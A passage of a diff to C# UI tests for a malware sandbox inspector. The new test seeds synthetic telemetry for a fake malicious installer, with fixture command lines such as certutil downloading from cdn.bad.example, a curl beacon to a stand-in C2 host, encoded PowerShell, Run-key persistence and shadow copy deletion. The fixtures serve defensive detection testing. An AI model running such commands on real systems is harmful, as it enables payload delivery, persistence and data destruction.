@@ -211,10 +211,10 @@ public sealed class InspectorUiTests : AvaloniaUiTestBase
             Assert.Equal(
                 [
                     Loc.Instance.InspectorTabAnalysis,
+                    Loc.Instance.InspectorTabReport,
                     Loc.Instance.InspectorTabGraph,
                     Loc.Instance.InspectorTabTimeline,
                     Loc.Instance.InspectorTabArtifacts,
-                    Loc.Instance.InspectorTabReport,
                     Loc.Instance.InspectorTabEvents,
                 ],
                 inspectorTabLabels);
@@ -3888,7 +3888,7 @@ public sealed class InspectorUiTests : AvaloniaUiTestBase
             await viewModel.Inspector.WaitForPendingPageQueryAsync();
             PumpUi(window);
             Assert.Equal(2, viewModel.Inspector.PagedApiEvents.Count);
-            Assert.All(viewModel.Inspector.PagedApiEvents, r => Assert.Equal("CryptoTls", r.RawCategory));
+            Assert.All(viewModel.Inspector.PagedApiEvents, r => Assert.Equal("crypto", r.RawCategory, ignoreCase: true));
 
             viewModel.Inspector.ClearActiveTabFiltersCommand.Execute(null);
             await viewModel.Inspector.WaitForPendingPageQueryAsync();
@@ -3918,7 +3918,7 @@ public sealed class InspectorUiTests : AvaloniaUiTestBase
             Assert.Equal(StatusIconState.Warning, detail.IconState);
 
             Assert.Contains(detail.Metadata, f => f.Label == Loc.Instance.InspectorColApiName && f.Value == "NtProtectVirtualMemory");
-            Assert.Contains(detail.Metadata, f => f.Label == Loc.Instance.InspectorColApiCategory && f.Value == Loc.Instance.InspectorApiCatMemory);
+            Assert.Contains(detail.Metadata, f => f.Label == Loc.Instance.InspectorColApiCategory && f.Value == Loc.Instance.InspectorApiCatMemoryInjection);
             Assert.Contains(detail.Metadata, f => f.Label == Loc.Instance.InspectorDetailCallerLabel && f.Value == "<unbacked>");
             Assert.Contains(detail.Metadata, f => f.Label == Loc.Instance.InspectorDetailCallerTierLabel && f.Value == Loc.Instance.InspectorApiCallerTierUnbacked);
             Assert.Contains(detail.Metadata, f => f.Label == Loc.Instance.InspectorColApiResult && f.Value == "0x00000000");
@@ -3953,7 +3953,7 @@ public sealed class InspectorUiTests : AvaloniaUiTestBase
             Assert.NotEqual(enDetailHeader, viewModel.Inspector.SelectedDetail!.HeaderTitle);
             Assert.Contains(
                 viewModel.Inspector.SelectedDetail!.Metadata,
-                f => f.Label == Loc.Instance.InspectorColApiCategory && f.Value == Loc.Instance.InspectorApiCatMemory);
+                f => f.Label == Loc.Instance.InspectorColApiCategory && f.Value == Loc.Instance.InspectorApiCatMemoryInjection);
             Assert.Contains(
                 viewModel.Inspector.SelectedDetail!.Metadata,
                 f => f.Label == Loc.Instance.InspectorDetailCallerTierLabel && f.Value == Loc.Instance.InspectorApiCallerTierUnbacked);
@@ -4183,16 +4183,16 @@ public sealed class InspectorUiTests : AvaloniaUiTestBase
             await viewModel.Inspector.WaitForPendingPageQueryAsync();
             PumpUi(window);
 
-            // 3. Cross-navigation: Process Detail Drawer -> View API calls -> scoped PID chip on API tab!
+            // 3. Cross-navigation: Process Detail Drawer -> View API calls -> shared Process Scope chip across Events sub-tabs!
             viewModel.Inspector.ViewSelectedProcessApiCallsCommand.Execute(null);
             await viewModel.Inspector.WaitForPendingPageQueryAsync();
             PumpUi(window);
             Assert.True(viewModel.Inspector.IsTabApi);
             Assert.Equal(3, viewModel.Inspector.PagedApiEvents.Count);
-            Assert.Single(viewModel.Inspector.ActiveTabFilterChips);
+            Assert.True(viewModel.Inspector.HasEventsProcessScope);
 
-            // Verify API category chip & FilterGroup stay synchronized (no contradictory Category AND clauses).
-            viewModel.Inspector.ClearActiveTabFiltersCommand.Execute(null);
+            // Clear Process Scope and verify API category chip filtering works cleanly.
+            viewModel.Inspector.ClearEventsProcessScopeCommand.Execute(null);
             await viewModel.Inspector.WaitForPendingPageQueryAsync();
             InspectorApiCategoryChip cryptoChip = Assert.Single(viewModel.Inspector.ApiCategoryChips, c => c.Key == InspectorSignalTaxonomy.CategoryCrypto);
             viewModel.Inspector.SelectApiCategoryChipCommand.Execute(cryptoChip);
@@ -5705,6 +5705,602 @@ public sealed class InspectorUiTests : AvaloniaUiTestBase
         {
             window.AllowExit = true;
             window.Close();
+        }
+    }
+
+    [AvaloniaFact]
+    public async Task BehaviorMonitoringRedesignAllModulesEndToEndAndScreenshots()
+    {
+        SandvisorLocalizer.SetLanguage(SandvisorLocalizer.SimplifiedChineseLanguageCode);
+        string? screenshotDir = Environment.GetEnvironmentVariable("SANDVISOR_CAPTURE_SCREENSHOTS");
+
+        // 0. 4-locale parity & zero-"融合" / zero-"已融合" invariant across all four App locales!
+        string[] allLocaleCodes =
+        [
+            SandvisorLocalizer.EnglishLanguageCode,
+            SandvisorLocalizer.SimplifiedChineseLanguageCode,
+            SandvisorLocalizer.TraditionalChineseLanguageCode,
+            SandvisorLocalizer.JapaneseLanguageCode,
+        ];
+        foreach (string lang in allLocaleCodes)
+        {
+            using (SandvisorLocalizer.BeginScope(lang))
+            {
+                Assert.DoesNotContain("融合", Loc.Instance.InspectorSourceFilterAll, StringComparison.Ordinal);
+                Assert.DoesNotContain("融合", Loc.Instance.InspectorSourceFilterEtwOnly, StringComparison.Ordinal);
+                Assert.DoesNotContain("融合", Loc.Instance.InspectorSourceFilterApiOnly, StringComparison.Ordinal);
+                Assert.DoesNotContain("融合", Loc.Instance.InspectorColSource, StringComparison.Ordinal);
+                Assert.DoesNotContain("融合", Loc.Instance.InspectorDrawerTabOverview, StringComparison.Ordinal);
+            }
+        }
+
+        Assert.Equal("实时分析", SandvisorLocalizer.BeginScope(SandvisorLocalizer.SimplifiedChineseLanguageCode) is var zhScope ? GetAndDispose(zhScope, () => Loc.Instance.InspectorTabAnalysis) : string.Empty);
+        Assert.Equal("Live Analysis", SandvisorLocalizer.BeginScope(SandvisorLocalizer.EnglishLanguageCode) is var enScope ? GetAndDispose(enScope, () => Loc.Instance.InspectorTabAnalysis) : string.Empty);
+        Assert.Equal("即時分析", SandvisorLocalizer.BeginScope(SandvisorLocalizer.TraditionalChineseLanguageCode) is var twScope ? GetAndDispose(twScope, () => Loc.Instance.InspectorTabAnalysis) : string.Empty);
+        Assert.Equal("リアルタイム分析", SandvisorLocalizer.BeginScope(SandvisorLocalizer.JapaneseLanguageCode) is var jaScope ? GetAndDispose(jaScope, () => Loc.Instance.InspectorTabAnalysis) : string.Empty);
+
+        static string GetAndDispose(IDisposable scope, Func<string> getter)
+        {
+            using (scope)
+            {
+                return getter();
+            }
+        }
+
+        DateTimeOffset t0 = new(2026, 6, 15, 12, 0, 0, TimeSpan.Zero);
+        SandvisorStateDocument seed = CreateSeedState("zh-CN");
+        var backend = new RecordingBackendClient(seed, CreateSeedRunning());
+
+        // Build rich 26-node causal telemetry (12 procs + 5 files + 4 reg + 5 net) + analysis slices + timeline + unified events!
+        List<TelemetryProcessRecord> procs =
+        [
+            new(1000, 400, "InvoiceTool-Setup.exe", @"C:\Users\admin\Downloads\InvoiceTool-Setup.exe", "\"InvoiceTool-Setup.exe\" /silent", t0, null, null, true, true, TelemetrySource.LiveKernel, ProcessStartKey: 10001),
+            new(1100, 1000, "powershell.exe", @"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe", "-enc SQBFAFgA...", t0.AddSeconds(3), null, null, true, false, TelemetrySource.LiveKernel, ProcessStartKey: 10002, ParentProcessStartKey: 10001),
+            new(1200, 1100, "rundll32.exe", @"C:\Windows\System32\rundll32.exe", "stage2.dll,Entry", t0.AddSeconds(8), null, null, true, false, TelemetrySource.LiveKernel, ProcessStartKey: 10003, ParentProcessStartKey: 10002, CreationMethod: "RemoteThread"),
+            new(1300, 1000, "cmd.exe", @"C:\Windows\System32\cmd.exe", "/c whoami", t0.AddSeconds(10), t0.AddSeconds(14), 0, false, false, TelemetrySource.LiveKernel, ProcessStartKey: 10004, ParentProcessStartKey: 10001),
+            new(1400, 1300, "certutil.exe", @"C:\Windows\System32\certutil.exe", "-urlcache -f https://cdn.bad.example/p.bin", t0.AddSeconds(11), t0.AddSeconds(13), 0, false, false, TelemetrySource.LiveKernel, ProcessStartKey: 10005, ParentProcessStartKey: 10004),
+            new(1500, 1100, "reg.exe", @"C:\Windows\System32\reg.exe", "add HKCU\\...\\Run", t0.AddSeconds(15), t0.AddSeconds(16), 0, false, false, TelemetrySource.LiveKernel, ProcessStartKey: 10006, ParentProcessStartKey: 10002),
+            new(1600, 1200, "svchost_helper.exe", @"C:\Temp\svchost_helper.exe", null, t0.AddSeconds(18), null, null, true, false, TelemetrySource.LiveKernel, ProcessStartKey: 10007, ParentProcessStartKey: 10003),
+            new(1700, 1600, "curl.exe", @"C:\Windows\System32\curl.exe", "https://api.c2.example/beacon", t0.AddSeconds(22), t0.AddSeconds(25), 0, false, false, TelemetrySource.LiveKernel, ProcessStartKey: 10008, ParentProcessStartKey: 10007),
+            new(1800, 1000, "msiexec.exe", @"C:\Windows\System32\msiexec.exe", "/i setup.msi", t0.AddSeconds(24), t0.AddSeconds(32), 0, false, false, TelemetrySource.LiveKernel, ProcessStartKey: 10009, ParentProcessStartKey: 10001),
+            new(1900, 1800, "conhost.exe", @"C:\Windows\System32\conhost.exe", null, t0.AddSeconds(25), t0.AddSeconds(32), 0, false, false, TelemetrySource.LiveKernel, ProcessStartKey: 10010, ParentProcessStartKey: 10009),
+            new(2000, 1100, "whoami.exe", @"C:\Windows\System32\whoami.exe", "/all", t0.AddSeconds(28), t0.AddSeconds(29), 0, false, false, TelemetrySource.LiveKernel, ProcessStartKey: 10011, ParentProcessStartKey: 10002),
+            new(2100, 1200, "vssadmin.exe", @"C:\Windows\System32\vssadmin.exe", "delete shadows /all", t0.AddSeconds(34), t0.AddSeconds(35), 0, false, false, TelemetrySource.LiveKernel, ProcessStartKey: 10012, ParentProcessStartKey: 10003),
+        ];
+
+        List<TelemetryFileEvent> files =
+        [
+            new(101, t0.AddSeconds(4), "Created", @"C:\Users\admin\AppData\Local\Temp\stage2.dll", "powershell.exe", 1100, 65536, "aaaa1111bbbb2222cccc3333dddd4444eeee5555ffff66667777888899990000", true, TelemetrySource.LiveKernel, ProcessStartKey: 10002),
+            new(102, t0.AddSeconds(9), "Modified", @"C:\Users\admin\Documents\budget.xlsx.locked", "rundll32.exe", 1200, 12400, null, true, TelemetrySource.LiveKernel, ProcessStartKey: 10003),
+            new(103, t0.AddSeconds(12), "Deleted", @"C:\Users\admin\AppData\Local\Temp\dropper_tmp.bat", "cmd.exe", 1300, 0, null, false, TelemetrySource.LiveKernel, ProcessStartKey: 10004),
+            new(104, t0.AddSeconds(20), "Created", @"C:\Users\admin\AppData\Roaming\Cache\cfg.dat", "svchost_helper.exe", 1600, 2048, null, true, TelemetrySource.LiveKernel, ProcessStartKey: 10007),
+            new(105, t0.AddSeconds(30), "Created", @"C:\Users\admin\Desktop\README_DECRYPT.txt", "rundll32.exe", 1200, 1024, null, true, TelemetrySource.LiveKernel, ProcessStartKey: 10003),
+        ];
+
+        List<TelemetryRegistryEvent> registry =
+        [
+            new(201, t0.AddSeconds(15), "SetValue", @"HKCU\Software\Microsoft\Windows\CurrentVersion\Run", "InvoiceUpdater", @"C:\Temp\svchost_helper.exe", "reg.exe", 1500, true, TelemetrySource.LiveKernel, ProcessStartKey: 10006),
+            new(202, t0.AddSeconds(17), "SetValue", @"HKCU\Software\Classes\mscfile\shell\open\command", "(Default)", @"C:\Temp\svchost_helper.exe", "powershell.exe", 1100, true, TelemetrySource.LiveKernel, ProcessStartKey: 10002),
+            new(203, t0.AddSeconds(21), "CreateKey", @"HKCU\Software\SandvisorTest\State", null, null, "svchost_helper.exe", 1600, false, TelemetrySource.LiveKernel, ProcessStartKey: 10007),
+            new(204, t0.AddSeconds(27), "DeleteValue", @"HKCU\Software\Microsoft\Windows\CurrentVersion\Explorer", "CleanFlag", null, "msiexec.exe", 1800, false, TelemetrySource.LiveKernel, ProcessStartKey: 10009),
+        ];
+
+        List<TelemetryNetworkEvent> network =
+        [
+            new(301, t0.AddSeconds(11), "TCP", "198.51.100.44", DomainName: "cdn.bad.example", RemotePort: 443, ProcessName: "certutil.exe", ProcessId: 1400, IsBlocked: false, BytesSent: 4096, Source: TelemetrySource.LiveKernel, ProcessStartKey: 10005),
+            new(302, t0.AddSeconds(22), "TCP", "203.0.113.88", DomainName: "api.c2.example", RemotePort: 8443, ProcessName: "curl.exe", ProcessId: 1700, IsBlocked: true, BytesSent: 8192, Source: TelemetrySource.LiveKernel, ProcessStartKey: 10008),
+            new(303, t0.AddSeconds(23), "DNS", "1.1.1.1", DomainName: "api.c2.example", RemotePort: 53, ProcessName: "curl.exe", ProcessId: 1700, IsBlocked: false, BytesSent: 128, Source: TelemetrySource.LiveKernel, ProcessStartKey: 10008),
+            new(304, t0.AddSeconds(26), "TCP", "192.168.1.10", DomainName: "nas.internal.local", RemotePort: 445, ProcessName: "svchost_helper.exe", ProcessId: 1600, IsBlocked: true, BytesSent: 512, Source: TelemetrySource.LiveKernel, ProcessStartKey: 10007),
+            new(305, t0.AddSeconds(33), "TCP", "203.0.113.99", DomainName: "exfil.bad.example", RemotePort: 443, ProcessName: "rundll32.exe", ProcessId: 1200, IsBlocked: true, BytesSent: 16384, Source: TelemetrySource.LiveKernel, ProcessStartKey: 10003),
+        ];
+
+        backend.SetTelemetry(ReviewSandboxId, new SandboxTelemetrySnapshot(
+            SandboxId: ReviewSandboxId,
+            SandboxName: "InvoiceTool-Setup.exe",
+            IsRunning: true,
+            CanOfflineScan: false,
+            HasOfflineScan: false,
+            LastOfflineScanUtc: null,
+            Processes: procs,
+            Files: files,
+            Registry: registry,
+            Network: network,
+            LastSequence: 400));
+
+        // Seed Detection Analysis with HasCoverageGap = true to PROVE P2 removes all partial-coverage clutter from Analysis & Timeline
+        // while quietly surfacing integrity metadata in Report!
+        List<DetectionSliceDto> slices = [];
+        int[] sliceScores = [98, 95, 91, 84, 72, 65, 58, 49, 41, 35, 31, 28];
+        for (int i = 0; i < sliceScores.Length; i++)
+        {
+            slices.Add(new DetectionSliceDto(
+                SliceIndex: i,
+                StartUtc: t0.AddSeconds(i * 5),
+                EndUtc: t0.AddSeconds((i + 1) * 5),
+                ActiveElapsedSec: i * 5.0,
+                SafetyScore: sliceScores[i],
+                SafetyDelta: i == 0 ? 0 : sliceScores[i] - sliceScores[i - 1],
+                IsPartial: i == 5,
+                GapReason: i == 5 ? "Synthetic partial gap" : null,
+                Source: "OfflineBaseline",
+                Drivers: i == 11
+                    ? [new DetectionSliceDriverDto("rule-poolparty", AstaRuleLayer.ApiHook, TelemetrySignalSeverity.Critical, 24.0, "PoolParty Worker Factory Injection")]
+                    : []));
+        }
+
+        backend.SetDetectionAnalysis(ReviewSandboxId, new DetectionAnalysisResponse(
+            SandboxId: ReviewSandboxId,
+            BootSeq: 1,
+            AnalysisRevision: 12,
+            HasData: true,
+            IsLegacyUnscored: false,
+            CurrentSafetyScore: 28,
+            LowestSafetyScore: 28,
+            LowestSafetyScoreElapsedSec: 55.0,
+            Verdict: DetectionVerdict.Malicious,
+            HardCeiling: 100,
+            HasCoverageGap: true,
+            CoverageGapReason: "Synthetic partial gap for P2 verification",
+            ActiveElapsedSec: 55.0,
+            BenignRadarAxes:
+            [
+                new DetectionRadarAxisDto("installer", 42),
+                new DetectionRadarAxisDto("updater", 18),
+                new DetectionRadarAxisDto("browser", 12),
+                new DetectionRadarAxisDto("dev", 8),
+                new DetectionRadarAxisDto("tools", 24),
+                new DetectionRadarAxisDto("office", 10),
+            ],
+            MaliciousRadarAxes:
+            [
+                new DetectionRadarAxisDto("stealer", 76),
+                new DetectionRadarAxisDto("ransomware", 88),
+                new DetectionRadarAxisDto("backdoor", 64),
+                new DetectionRadarAxisDto("miner", 10),
+                new DetectionRadarAxisDto("worm", 32),
+                new DetectionRadarAxisDto("loader", 82),
+            ],
+            AttckHits:
+            [
+                new DetectionAttckHitDto("T1055", "Defense Evasion", TelemetrySignalSeverity.Critical, 3, ["f-1"]),
+                new DetectionAttckHitDto("T1489", "Impact", TelemetrySignalSeverity.High, 1, ["f-2"]),
+            ],
+            Slices: slices,
+            Findings:
+            [
+                new DetectionFindingDto("f-1", 1, AstaRuleLayer.ApiHook, "rule-poolparty", "injection", "root", TelemetrySignalSeverity.Critical, TelemetryTrustLevel.GuestReported, "PoolParty Worker Factory Injection", "TpAllocWork targeting rundll32.exe", ["T1055"], 1, t0.AddSeconds(8), t0.AddSeconds(8), "powershell.exe", 1100, true, ["TpAllocWork -> STATUS_SUCCESS"]),
+                new DetectionFindingDto("f-2", 1, AstaRuleLayer.Specific, "rule-vss", "ransomware", "root", TelemetrySignalSeverity.High, TelemetryTrustLevel.GuestReported, "Shadow Copy Deletion", "vssadmin delete shadows /all", ["T1489"], 1, t0.AddSeconds(34), t0.AddSeconds(34), "vssadmin.exe", 2100, true, ["vssadmin.exe delete shadows /all"]),
+            ],
+            ActiveDecisionModelName: "Built-in Offline Baseline",
+            IsUsingOfflineBaseline: true));
+
+        backend.SetDetectionReport(ReviewSandboxId, new DetectionReportResponse(
+            SandboxId: ReviewSandboxId,
+            ReportRevision: 1,
+            HasReport: true,
+            CanGenerateInterim: true,
+            CooldownRemainingSeconds: 0,
+            IsGenerationInProgress: false,
+            LatestReport: new DetectionReportDto(
+                ReportId: 1,
+                BootSeq: 1,
+                GeneratedUtc: t0.AddSeconds(56),
+                ReportKind: DetectionReportKind.Final,
+                IsInterim: false,
+                IsStaleAfterOfflineScan: false,
+                ModelProfileId: null,
+                ModelDisplayName: "Built-in Deterministic Summary",
+                IsDeterministicFallback: true,
+                FallbackReason: null,
+                FinalSafetyScore: 28,
+                LowestSafetyScore: 28,
+                Verdict: DetectionVerdict.Malicious,
+                Kpi: new DetectionReportKpiDto(28, 28, 55.0, 55.0, 12, 5, 2, 2, 2, 3, 2, false, false),
+                ExecutiveSummary: "InvoiceTool-Setup.exe performed remote injection and shadow copy deletion.",
+                Sections: [new DetectionReportSectionDto("Execution Chain", "PowerShell launched rundll32.exe and attempted shadow copy deletion.")],
+                SummaryParagraphs: ["InvoiceTool-Setup.exe performed remote injection and shadow copy deletion."],
+                CitedFindingIds: ["f-1", "f-2"],
+                RecommendedActions: ["Quarantine sample and inspect dropped artifacts."])));
+
+        // Seed Unified Events (E1) covering ETW+API dual-source, ETW-only, API-only, and Memory & Injection APIs!
+        backend.SetUnifiedEvents(ReviewSandboxId,
+        [
+            new UnifiedBehaviorEventDto(1001, UnifiedBehaviorDomain.Files, null, "file_events", 101, t0.AddSeconds(4), UnifiedSourceMask.EtwAndApi, "Created", @"C:\Users\admin\AppData\Local\Temp\stage2.dll", "NtCreateFile + ETW", true, 1100, 10002, "powershell.exe", "NtCreateFile", "0x0", 1, 2, SizeOrBytes: 65536, CanExtract: true),
+            new UnifiedBehaviorEventDto(1002, UnifiedBehaviorDomain.Files, null, "file_events", 102, t0.AddSeconds(9), UnifiedSourceMask.Etw, "Modified", @"C:\Users\admin\Documents\budget.xlsx.locked", null, true, 1200, 10003, "rundll32.exe", null, null, 0, 1, SizeOrBytes: 12400, CanExtract: true),
+            new UnifiedBehaviorEventDto(1003, UnifiedBehaviorDomain.Files, null, "api_events", 501, t0.AddSeconds(13), UnifiedSourceMask.Api, "CreateFileW", @"C:\Users\admin\AppData\Local\Temp\hook_only.bin", "CreateFileW", false, 1100, 10002, "powershell.exe", "CreateFileW", "0x0", 1, 1),
+            new UnifiedBehaviorEventDto(2001, UnifiedBehaviorDomain.Registry, null, "registry_events", 201, t0.AddSeconds(15), UnifiedSourceMask.EtwAndApi, "SetValue", @"HKCU\Software\Microsoft\Windows\CurrentVersion\Run", @"C:\Temp\svchost_helper.exe", true, 1500, 10006, "reg.exe", "RegSetValueExW", "0", 1, 2, ValueName: "InvoiceUpdater", ValueData: @"C:\Temp\svchost_helper.exe", IsPersistence: true),
+            new UnifiedBehaviorEventDto(3001, UnifiedBehaviorDomain.Network, null, "network_events", 302, t0.AddSeconds(22), UnifiedSourceMask.EtwAndApi, "TCP", "api.c2.example:8443", "Blocked", true, 1700, 10008, "curl.exe", "connect", "0", 1, 2, Protocol: "TCP", RemotePort: 8443, DomainName: "api.c2.example", IsBlocked: true),
+            new UnifiedBehaviorEventDto(4001, UnifiedBehaviorDomain.Api, "memory", "api_events", 601, t0.AddSeconds(8), UnifiedSourceMask.Api, "TpAllocWork", "target_pid=1200, worker_factory=0x1a0", "PoolParty injection primitive", true, 1100, 10002, "powershell.exe", "TpAllocWork", "0x0", 2, 1, ModuleName: "ntdll.dll", CallerModule: "unbacked", ThreadId: 4040),
+            new UnifiedBehaviorEventDto(4002, UnifiedBehaviorDomain.Api, "crypto", "api_events", 602, t0.AddSeconds(22), UnifiedSourceMask.Api, "SSL_write", "POST /beacon HTTP/1.1", "Encrypted beacon", false, 1700, 10008, "curl.exe", "SSL_write", "0", 1, 1, ModuleName: "libssl.dll", CallerModule: "curl.exe", ThreadId: 4041),
+        ]);
+        backend.SetUnifiedEvidence(ReviewSandboxId, 1001,
+        [
+            new UnifiedBehaviorEvidenceRef("file_events", 101, "ETW", t0.AddSeconds(4), @"Created: C:\Users\admin\AppData\Local\Temp\stage2.dll", "Size: 65536 B"),
+            new UnifiedBehaviorEvidenceRef("api_events", 500, "API", t0.AddSeconds(4).AddMilliseconds(40), "ntdll.dll!NtCreateFile -> 0x0", @"path=\??\C:\Users\admin\AppData\Local\Temp\stage2.dll"),
+        ]);
+
+        // Seed Timeline with multiple density buckets and events spanning 0..40s.
+        List<TimelineDensityBucketDto> tlBuckets = [];
+        for (int b = 0; b < 20; b++)
+        {
+            tlBuckets.Add(new TimelineDensityBucketDto(
+                b, t0.AddSeconds(b * 2), t0.AddSeconds((b + 1) * 2),
+                TotalCount: (b % 4) + 2, FileCount: 1, RegistryCount: 1, NetworkCount: 0, ApiCount: 1, SignalCount: b == 4 ? 1 : 0,
+                MaxSeverity: b == 4 ? TelemetrySignalSeverity.Critical : TelemetrySignalSeverity.Info));
+        }
+
+        List<TimelineEventDto> tlEvents =
+        [
+            new(1, t0.AddSeconds(4), "File", "Created", @"C:\Users\admin\AppData\Local\Temp\stage2.dll", null, 1100, 10002, "powershell.exe", TelemetrySignalSeverity.Low, TelemetryTrustLevel.GuestReported, TelemetrySource.LiveKernel),
+            new(2, t0.AddSeconds(8), "Api", "TpAllocWork", "target_pid=1200", null, 1100, 10002, "powershell.exe", TelemetrySignalSeverity.Critical, TelemetryTrustLevel.GuestReported, TelemetrySource.UserApiHook),
+            new(3, t0.AddSeconds(15), "Registry", "SetValue", @"HKCU\...\Run\InvoiceUpdater", null, 1500, 10006, "reg.exe", TelemetrySignalSeverity.Medium, TelemetryTrustLevel.GuestReported, TelemetrySource.LiveKernel),
+            new(4, t0.AddSeconds(22), "Network", "TCP", "api.c2.example:8443", null, 1700, 10008, "curl.exe", TelemetrySignalSeverity.High, TelemetryTrustLevel.GuestReported, TelemetrySource.LiveKernel),
+        ];
+
+        backend.SetTimeline(ReviewSandboxId, new SandboxTimelineResponse(
+            SandboxId: ReviewSandboxId,
+            Page: 1,
+            PageSize: 500,
+            TotalCount: 600,
+            TotalPages: 2,
+            LastSequence: 400,
+            SessionStartUtc: t0,
+            SessionEndUtc: t0.AddSeconds(40),
+            ProcessSpans: procs.Take(6).Select((p, idx) => new TimelineProcessSpanDto(
+                InspectorViewModel.GetProcessItemKey(p), p.ProcessId, p.ParentProcessId, p.ProcessStartKey, p.ImageName, p.ImagePath,
+                p.StartedAtUtc, p.ExitedAtUtc, p.IsAlive, p.IsTrackedRoot, idx == 0 ? 0 : 1,
+                idx == 1 ? TelemetrySignalSeverity.Critical : TelemetrySignalSeverity.Info,
+                SignalCount: idx == 1 ? 2 : 0)).ToList(),
+            DensityBuckets: tlBuckets,
+            Events: tlEvents));
+
+        using var rail = new RecordingRailSessionController();
+        using var viewModel = new MainViewModel(backend, rail);
+        viewModel.Inspector.SearchDebounceDelay = TimeSpan.Zero;
+        var window = new MainWindow(viewModel, ownsViewModel: false, enableBackgroundPolling: false)
+        {
+            Width = 1160,
+            Height = 700,
+        };
+        window.Show();
+        try
+        {
+            await viewModel.RefreshStateAsync();
+            viewModel.NavigateInspectorCommand.Execute(null);
+            viewModel.Inspector.OpenSandboxDetailCommand.Execute(viewModel.Inspector.SelectedSandbox);
+            await viewModel.Inspector.RefreshTelemetryAsync();
+            PumpUi(window);
+
+            InspectorView inspectorView = FindSingleDescendant<InspectorView>(window);
+
+            // 1. Primary Tab Order & Live Analysis (P2 + Slim 4px C2)
+            List<string> tabLabels = inspectorView.GetVisualDescendants()
+                .OfType<Button>()
+                .Where(b => b.Classes.Contains("TabBtn"))
+                .Select(b => b.Content?.ToString() ?? string.Empty)
+                .ToList();
+            Assert.Equal(["实时分析", "报告", "关系图", "时间线", "衍生物", "事件"], tabLabels);
+
+            // P2 check: zero "部分采集" text anywhere on Live Analysis!
+            InspectorAnalysisView analysisView = FindSingleDescendant<InspectorAnalysisView>(inspectorView);
+            Assert.DoesNotContain(
+                analysisView.GetVisualDescendants().OfType<TextBlock>().Where(tb => tb.IsEffectivelyVisible),
+                tb => (tb.Text ?? string.Empty).Contains("部分采集", StringComparison.Ordinal));
+
+            // C2 Slim 4px Score Chart: bare wheel MUST NOT hijack scrolling; Ctrl+Wheel zooms X; AutoFitY & ResetZoom work!
+            ScoreTimelineCanvas scoreChart = Assert.Single(analysisView.GetVisualDescendants().OfType<ScoreTimelineCanvas>());
+            double xSpanBefore = scoreChart.ViewXMax - scoreChart.ViewXMin;
+            Point? chartOrigin = scoreChart.TranslatePoint(new Point(0, 0), window);
+            Assert.NotNull(chartOrigin);
+            Point chartCenter = chartOrigin.Value + new Point(scoreChart.Bounds.Width * 0.5, scoreChart.Bounds.Height * 0.45);
+
+            // Bare wheel -> must NOT zoom X!
+            window.MouseWheel(chartCenter, new Vector(0, 2), RawInputModifiers.None);
+            PumpUi(window);
+            Assert.Equal(xSpanBefore, scoreChart.ViewXMax - scoreChart.ViewXMin, precision: 2);
+
+            // Ctrl+Wheel -> zooms X cleanly!
+            window.MouseWheel(chartCenter, new Vector(0, 2), RawInputModifiers.Control);
+            PumpUi(window);
+            Assert.True((scoreChart.ViewXMax - scoreChart.ViewXMin) < xSpanBefore - 0.5, "Ctrl+Wheel must zoom ScoreTimelineCanvas X-axis.");
+            Assert.True(scoreChart.IsZoomed);
+
+            scoreChart.ResetZoom();
+            PumpUi(window);
+            Assert.False(scoreChart.IsZoomed);
+
+            viewModel.Notifications.Clear();
+            CaptureIfRequested(window, screenshotDir, "redesign-analysis-light.png");
+
+            viewModel.Settings.SetThemeDarkCommand.Execute(null);
+            await viewModel.Settings.WaitForPendingSaveAsync();
+            PumpUi(window);
+            viewModel.Notifications.Clear();
+            CaptureIfRequested(window, screenshotDir, "redesign-analysis-dark.png");
+
+            viewModel.Settings.SetThemeLightCommand.Execute(null);
+            await viewModel.Settings.WaitForPendingSaveAsync();
+            PumpUi(window);
+
+            // 2. Report Tab (#2 right after Live Analysis) with quiet P2 telemetry integrity metadata footer!
+            viewModel.Inspector.SelectTabReportCommand.Execute(null);
+            PumpUi(window);
+            InspectorReportView reportView = FindSingleDescendant<InspectorReportView>(inspectorView);
+            Assert.Contains(
+                reportView.GetVisualDescendants().OfType<TextBlock>().Where(tb => tb.IsEffectivelyVisible),
+                tb => string.Equals(tb.Text, Loc.Instance.InspectorReportTelemetryPartial, StringComparison.Ordinal));
+            CaptureIfRequested(window, screenshotDir, "redesign-report-light.png");
+
+            // 3. G2 Causal Swimlane Graph: 26 nodes zero pairwise AABB overlap + zero-jump live arrival + 20fps ambient float auto-pause!
+            viewModel.Inspector.SelectTabGraphCommand.Execute(null);
+            PumpUi(window);
+            BehaviorGraphCanvas graphCanvas = inspectorView.FindControl<BehaviorGraphCanvas>("BehaviorGraphControl")!;
+            IReadOnlyList<BehaviorGraphNode> initialNodes = viewModel.Inspector.GraphModel.Nodes;
+            Assert.Equal(26, initialNodes.Count);
+            AssertZeroGraphOverlaps(graphCanvas, initialNodes);
+
+            // Physics timer MUST stay false at rest; Ambient float MUST run at 20fps when visible, animations on, <= 60 nodes!
+            Assert.False(graphCanvas.IsPhysicsTimerRunning);
+            Assert.True(graphCanvas.IsAmbientFloatRunning);
+
+            // Record all 26 existing BasePositions, then push 4 brand-new live nodes -> existing 26 MUST NOT jump, and all 30 have 0 overlaps!
+            Dictionary<string, Point> anchoredBefore = initialNodes.ToDictionary(static n => n.Id, static n => n.BasePosition, StringComparer.Ordinal);
+            List<BehaviorGraphNode> extendedNodes = [.. initialNodes];
+            List<BehaviorGraphEdge> extendedEdges = [.. viewModel.Inspector.GraphModel.Edges];
+            for (int k = 1; k <= 4; k++)
+            {
+                string newId = $"live-node-{k}";
+                extendedNodes.Add(new BehaviorGraphNode
+                {
+                    Id = newId,
+                    Kind = BehaviorGraphNodeKind.File,
+                    Label = $"live_drop_{k}.bin",
+                    SubLabel = "新建",
+                });
+                extendedEdges.Add(new BehaviorGraphEdge { SourceId = initialNodes[1].Id, TargetId = newId });
+            }
+
+            graphCanvas.Graph = new BehaviorGraphModel { Nodes = extendedNodes, Edges = extendedEdges };
+            PumpUi(window);
+
+            foreach (BehaviorGraphNode orig in initialNodes)
+            {
+                Assert.Equal(anchoredBefore[orig.Id], orig.BasePosition);
+            }
+
+            AssertZeroGraphOverlaps(graphCanvas, extendedNodes);
+
+            // Ambient float MUST auto-pause when EnableAnimations == false OR when Nodes.Count > 60!
+            graphCanvas.EnableAnimations = false;
+            PumpUi(window);
+            Assert.False(graphCanvas.IsAmbientFloatRunning);
+            graphCanvas.EnableAnimations = true;
+            PumpUi(window);
+            Assert.True(graphCanvas.IsAmbientFloatRunning);
+
+            List<BehaviorGraphNode> crowdNodes = [.. extendedNodes];
+            for (int c = 1; c <= 35; c++)
+            {
